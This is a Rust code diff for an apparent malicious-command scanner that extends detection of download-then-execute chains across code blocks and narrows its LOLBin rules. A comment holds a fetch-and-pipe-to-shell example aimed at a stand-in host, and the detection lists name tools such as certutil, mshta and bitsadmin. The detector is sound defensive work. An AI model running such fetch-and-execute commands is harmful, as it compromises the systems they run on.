@@ -1,6 +1,9 @@
 use std::collections::HashSet;
 
-use crate::chain::{base_name, is_interpreter, is_python, runs_downloaded_file, skip_wrappers};
+use crate::chain::{
+    CrossBlockTracker, base_name, command_download_hits, is_interpreter, is_python,
+    runs_downloaded_file, skip_wrappers,
+};
 use crate::credentials::credential_access_hits;
 use crate::deobfuscate::deobfuscate;
 use crate::installer::is_plain_allowlisted_install;
@@ -59,11 +62,28 @@ fn run_document_inspection(
     let mut max_rounds = 1usize;
     let mut truncated = truncated || snippets.len() > MAX_SNIPPETS;
     let mut seen_urls: HashSet<String> = HashSet::new();
+    let mut cross_block = CrossBlockTracker::default();
+    let mut cross_block_triggered = false;
 
     for snippet in snippets.into_iter().take(MAX_SNIPPETS) {
         let sub = run_command_inspection(&snippet, false, &[], cfg, r4_lure.clone());
         max_rounds = max_rounds.max(sub.rounds);
         truncated |= sub.truncated;
+
+        // Track downloaded filenames from untrusted snippets across separate code blocks so
+        // Block 1 (`curl ... -o x.sh`) + Block 2 (`bash x.sh`) is caught without flagging
+        // allowlisted two-step official installers or unrelated files.
+        let sub_lower = sub.deobfuscated.to_ascii_lowercase();
+        let has_untrusted_source = !sub.extracted_urls.is_empty()
+            && sub
+                .extracted_urls
+                .iter()
+                .any(|u| u.classification != UrlClassification::Allowlisted);
+        if cross_block.has_tracked_files() && cross_block.scan_snippet(&sub_lower) {
+            cross_block_triggered = true;
+        } else if has_untrusted_source || !sub.obfuscations.is_empty() {
+            let _ = cross_block.scan_snippet(&sub_lower);
+        }
 
         if sub.severity > worst_severity
             || (sub.severity == worst_severity && !sub.obfuscations.is_empty() && all_obf.is_empty())
@@ -95,6 +115,31 @@ fn run_document_inspection(
                 all_findings.push(f);
             }
         }
+    }
+
+    // Surface cross-block download-then-execute findings (Block 1 downloads x, Block 2 runs x).
+    if cross_block_triggered && worst_severity < Severity::High {
+        let sev = if r4_lure.is_some() || !all_obf.is_empty() {
+            Severity::Critical
+        } else {
+            Severity::High
+        };
+        let hosts = format_defanged_hosts(&all_urls);
+        let summary = if hosts.is_empty() {
+            "Comment downloads a file in one snippet and executes it in another.".to_string()
+        } else {
+            format!(
+                "Comment downloads a file from {} and executes it in a subsequent snippet.",
+                hosts
+            )
+        };
+        worst_severity = worst_severity.max(sev);
+        all_findings.push(Finding {
+            rule: RuleId::R3,
+            severity: sev,
+            summary,
+            detail: "Tracked downloaded filename from an earlier code block being executed in a later snippet.".to_string(),
+        });
     }
 
     // If R4 lure was found in surrounding prose and no snippet produced a finding yet, surface R4
@@ -461,18 +506,11 @@ fn analyze_primitives(text: &str, urls: &[ExtractedUrl]) -> PrimitiveSignals {
     let lower = text.to_ascii_lowercase();
 
     // --- Download primitives ---
-    let ps_downloads = [
-        ("irm", "irm"),
-        ("iwr", "iwr"),
-        ("invoke-restmethod", "Invoke-RestMethod"),
-        ("invoke-webrequest", "Invoke-WebRequest"),
-        ("start-bitstransfer", "Start-BitsTransfer"),
-    ];
-    for (kw, label) in ps_downloads {
-        if has_word(&lower, kw) {
-            sig.has_download = true;
-            push_hit(&mut sig.download_hits, label);
-        }
+    // Require download CLIs (`curl`, `wget`, `irm`, `iwr`, `Start-BitsTransfer`) to appear in
+    // command position so package installs (`apt install curl`) or prose args do not count.
+    for label in command_download_hits(&lower) {
+        sig.has_download = true;
+        push_hit(&mut sig.download_hits, label);
     }
 
     for (sub, label) in [
@@ -485,18 +523,6 @@ fn analyze_primitives(text: &str, urls: &[ExtractedUrl]) -> PrimitiveSignals {
         ("requests.get(", "python requests.get"),
     ] {
         if lower.contains(sub) {
-            sig.has_download = true;
-            push_hit(&mut sig.download_hits, label);
-        }
-    }
-
-    for (kw, label) in [
-        ("curl", "curl"),
-        ("curl.exe", "curl.exe"),
-        ("wget", "wget"),
-        ("wget.exe", "wget.exe"),
-    ] {
-        if has_word(&lower, kw) {
             sig.has_download = true;
             push_hit(&mut sig.download_hits, label);
         }
@@ -589,18 +615,19 @@ fn analyze_primitives(text: &str, urls: &[ExtractedUrl]) -> PrimitiveSignals {
         ("invoke-expression", "Invoke-Expression"),
         ("icm", "Invoke-Command"),
         ("invoke-command", "Invoke-Command"),
-        ("start-process", "Start-Process"),
-        ("saps", "Start-Process"),
-        ("wscript", "wscript"),
-        ("wscript.exe", "wscript"),
-        ("cscript", "cscript"),
-        ("cscript.exe", "cscript"),
     ];
     for (kw, label) in ps_execs {
         if has_word(&lower, kw) {
             sig.has_exec = true;
             push_hit(&mut sig.exec_hits, label);
         }
+    }
+
+    // Direct remote launch via Start-Process / wscript / cscript (local file launches are
+    // handled by `chain::runs_downloaded_file` only when the target was downloaded).
+    if let Some(label) = detect_remote_launcher(&lower) {
+        sig.has_exec = true;
+        push_hit(&mut sig.exec_hits, label);
     }
 
     // PowerShell call operator `& (irm ...)` or `. (irm ...)`
@@ -702,18 +729,16 @@ fn analyze_primitives(text: &str, urls: &[ExtractedUrl]) -> PrimitiveSignals {
         push_hit(&mut sig.exec_hits, "chained binary/script execution");
     }
 
-    // `cmd /c` / `cmd.exe /c`
-    if (has_word(&lower, "cmd") || has_word(&lower, "cmd.exe"))
-        && (lower.contains(" /c ") || lower.contains(" /c\"") || lower.contains(" /k "))
-    {
+    // `cmd /c` / `cmd.exe /c` only when its own command segment carries a download, remote URL,
+    // UNC share, or LOLBin (running a downloaded local file is handled by `chain.rs`).
+    if has_remote_cmd_c(&lower) {
         sig.has_exec = true;
         push_hit(&mut sig.exec_hits, "cmd /c");
     }
 
-    // `rundll32` with javascript/vbscript or URL
-    if (has_word(&lower, "rundll32") || has_word(&lower, "rundll32.exe"))
-        && (lower.contains("javascript:") || lower.contains("vbscript:") || !urls.is_empty())
-    {
+    // `rundll32` only when its own segment has javascript:/vbscript: or a remote URL/UNC
+    // (running a downloaded local DLL is handled by `chain.rs`).
+    if has_remote_rundll32(&lower) {
         sig.has_exec = true;
         push_hit(&mut sig.exec_hits, "rundll32");
     }
@@ -824,15 +849,50 @@ fn analyze_primitives(text: &str, urls: &[ExtractedUrl]) -> PrimitiveSignals {
 
 fn detect_pipe_to_interpreter(lower: &str) -> Option<&'static str> {
     let mut python_runs_input: Option<bool> = None;
-    let mut search = lower;
-    while let Some(pipe_idx) = search.find('|') {
-        let after = &search[pipe_idx + 1..];
-        // Skip `||` boolean OR
-        if let Some(rest) = after.strip_prefix('|') {
-            search = rest;
+    let mut offset = 0usize;
+    let mut prev_pos = 0usize;
+    let mut pipeline_has_non_file_source = false;
+
+    while let Some(rel_idx) = lower[offset..].find('|') {
+        let pipe_idx = offset + rel_idx;
+        let after = &lower[pipe_idx + 1..];
+        // Skip `||` boolean OR (starts a new pipeline)
+        if after.starts_with('|') {
+            offset = pipe_idx + 2;
+            prev_pos = offset;
+            pipeline_has_non_file_source = false;
             continue;
         }
-        search = after;
+        offset = pipe_idx + 1;
+
+        // Inspect only the chunk since the previous pipe so the loop stays strictly O(n).
+        let chunk = &lower[prev_pos..pipe_idx];
+        prev_pos = offset;
+        let stage_before = match chunk.rfind(['\n', ';']) {
+            Some(i) => {
+                pipeline_has_non_file_source = false;
+                &chunk[i + 1..]
+            }
+            None => chunk,
+        };
+        let stage_before = match stage_before.rfind("&&") {
+            Some(i) => {
+                pipeline_has_non_file_source = false;
+                &stage_before[i + 2..]
+            }
+            None => stage_before,
+        };
+        if !stage_is_plain_local_file_read(stage_before) {
+            pipeline_has_non_file_source = true;
+        }
+
+        // If the entire pipeline upstream of `|` is a plain local file read (`cat other.sh | bash`)
+        // with no download, decode, or subshell, leave it to `chain.rs` so only downloaded files
+        // trigger a finding.
+        if !pipeline_has_non_file_source {
+            continue;
+        }
+
         // Handle bash `|&` (pipe stdout+stderr into next command)
         let after = after.strip_prefix('&').unwrap_or(after).trim_start();
         // Stop at the end of this command: `|sh|tee` still runs `sh`, arguments on a later line
@@ -967,6 +1027,118 @@ fn has_shell_eval_or_subshell(lower: &str) -> bool {
         && (lower.contains("$(") || lower.contains('`'));
     let has_eval = has_word(lower, "eval") && (lower.contains("$(") || lower.contains('`'));
     has_c_exec || has_eval || runs_downloaded_process_substitution(lower)
+}
+
+/// Returns true when a pipeline stage is strictly a local file reader (`cat foo.sh`, `type a.ps1`)
+/// with no download, decoder, or subshell, so `chain.rs` decides whether the file was downloaded.
+fn stage_is_plain_local_file_read(stage: &str) -> bool {
+    let trimmed = stage.trim();
+    if trimmed.is_empty()
+        || trimmed.contains("$(")
+        || trimmed.contains("<(")
+        || trimmed.contains('`')
+        || trimmed.contains("http://")
+        || trimmed.contains("https://")
+        || trimmed.contains("ftp://")
+        || trimmed.contains("base64")
+    {
+        return false;
+    }
+    let tokens: Vec<&str> = trimmed.split_whitespace().take(MAX_STAGE_TOKENS).collect();
+    let Some(cmd) = tokens.get(skip_wrappers(&tokens)..).filter(|c| !c.is_empty()) else {
+        return false;
+    };
+    let head = base_name(cmd[0]);
+    let head = head.strip_suffix(".exe").unwrap_or(head);
+    matches!(
+        head,
+        "cat" | "type" | "get-content" | "gc" | "head" | "tail" | "more" | "less"
+    ) && cmd.len() >= 2
+}
+
+/// Direct remote launch via `Start-Process` / `saps` / `wscript` / `cscript` when a remote URL
+/// or UNC path appears in the same command segment.
+fn detect_remote_launcher(lower: &str) -> Option<&'static str> {
+    for segment in lower.split(['\n', ';', '|']) {
+        for sub in segment.split("&&") {
+            let trimmed = sub.trim();
+            if trimmed.is_empty() {
+                continue;
+            }
+            let has_remote = trimmed.contains("http://")
+                || trimmed.contains("https://")
+                || trimmed.contains("ftp://")
+                || trimmed.contains("\\\\");
+            if !has_remote {
+                continue;
+            }
+            if has_word(trimmed, "start-process") || has_word(trimmed, "saps") {
+                return Some("Start-Process");
+            }
+            if has_word(trimmed, "wscript") || has_word(trimmed, "wscript.exe") {
+                return Some("wscript");
+            }
+            if has_word(trimmed, "cscript") || has_word(trimmed, "cscript.exe") {
+                return Some("cscript");
+            }
+        }
+    }
+    None
+}
+
+/// `cmd /c` / `cmd.exe /c` only when its own command segment carries a download, remote URL,
+/// UNC share, or self-executing LOLBin.
+fn has_remote_cmd_c(lower: &str) -> bool {
+    for segment in lower.split(['\n', ';', '|']) {
+        for sub in segment.split("&&") {
+            if !(has_word(sub, "cmd") || has_word(sub, "cmd.exe")) {
+                continue;
+            }
+            if !(sub.contains(" /c ") || sub.contains(" /c\"") || sub.contains(" /k ")) {
+                continue;
+            }
+            if sub.contains("http://")
+                || sub.contains("https://")
+                || sub.contains("ftp://")
+                || sub.contains("\\\\")
+                || has_word(sub, "curl")
+                || has_word(sub, "curl.exe")
+                || has_word(sub, "wget")
+                || has_word(sub, "certutil")
+                || has_word(sub, "bitsadmin")
+                || has_word(sub, "mshta")
+                || has_word(sub, "msiexec")
+                || has_word(sub, "powershell")
+                || has_word(sub, "pwsh")
+                || has_word(sub, "finger")
+                || has_word(sub, "nslookup")
+            {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+/// `rundll32` only when its own segment has `javascript:`, `vbscript:`, or a remote URL/UNC.
+fn has_remote_rundll32(lower: &str) -> bool {
+    for segment in lower.split(['\n', ';', '|']) {
+        for sub in segment.split("&&") {
+            if !(has_word(sub, "rundll32") || has_word(sub, "rundll32.exe")) {
+                continue;
+            }
+            if sub.contains("javascript:")
+                || sub.contains("vbscript:")
+                || sub.contains("http://")
+                || sub.contains("https://")
+                || sub.contains("ftp://")
+                || sub.contains("\\\\")
+            {
+                return true;
+            }
+        }
+    }
+    false
 }
 
 /// Returns true only when `msiexec` receives a remote URL, host or UNC path as an operand, not when
@@ -1207,21 +1379,16 @@ fn extract_document_snippets(text: &str) -> Vec<String> {
             continue;
         }
 
-        let candidate = if line_looks_like_command(cleaned) {
-            Some(cleaned)
-        } else if let Some((label, after_colon)) = cleaned.split_once(':') {
-            let after = after_colon.trim();
-            if label.len() <= 28 && after.len() >= 8 && line_looks_like_command(after) {
-                Some(after)
-            } else {
-                None
-            }
-        } else {
-            None
-        };
+        push_command_line_or_labeled(cleaned, &mut snippets);
 
-        if let Some(cmd_line) = candidate {
-            snippets.push(cmd_line);
+        // Handle Markdown bold/italic emphasis splitting commands outside fences
+        // (e.g. `**c**url -s http://drop.example/a | **s**h` or `__i__ex (irm ...)`).
+        if cleaned.contains("**") || cleaned.contains("__") {
+            let de_emph = cleaned.replace("**", "").replace("__", "");
+            let de_emph = strip_markdown_line_prefix(de_emph.trim());
+            if de_emph.len() >= 8 {
+                push_command_line_or_labeled(de_emph, &mut snippets);
+            }
         }
     }
 
@@ -1255,16 +1422,20 @@ fn extract_html_snippets(text: &str, snippets: &mut SnippetSet) {
                 break;
             };
             let content_start = after_name + gt_rel + 1;
-            let Some(close_rel) = lower[content_start..].find(close_tag) else {
-                break;
+            // GitHub renders unclosed `<pre>` / `<code>` through the end of the body.
+            let (content_end, next_pos) = match lower[content_start..].find(close_tag) {
+                Some(close_rel) => (
+                    content_start + close_rel,
+                    content_start + close_rel + close_tag.len(),
+                ),
+                None => (text.len(), text.len()),
             };
-            let content_end = content_start + close_rel;
             let cleaned = normalize_html_fragment(&text[content_start..content_end]);
             let trimmed = cleaned.trim();
             if trimmed.len() >= 6 {
                 snippets.push(trimmed);
             }
-            pos = content_end + close_tag.len();
+            pos = next_pos;
         }
     }
 
@@ -1275,9 +1446,29 @@ fn extract_html_snippets(text: &str, snippets: &mut SnippetSet) {
         }
         let normalized = normalize_html_fragment(line);
         let cleaned = strip_markdown_line_prefix(normalized.trim());
-        if cleaned.len() >= 8 && line_looks_like_command(cleaned) {
-            snippets.push(cleaned);
+        if cleaned.len() >= 8 {
+            push_command_line_or_labeled(cleaned, snippets);
         }
+    }
+}
+
+fn push_command_line_or_labeled(cleaned: &str, snippets: &mut SnippetSet) {
+    if let Some((label, after_colon)) = cleaned.split_once(':') {
+        if after_colon.starts_with(char::is_whitespace) {
+            let after = after_colon.trim();
+            if label.len() <= 28
+                && !label.contains('/')
+                && !label.contains('\\')
+                && after.len() >= 8
+                && line_looks_like_command(after)
+            {
+                snippets.push(after);
+                return;
+            }
+        }
+    }
+    if line_looks_like_command(cleaned) {
+        snippets.push(cleaned);
     }
 }
 
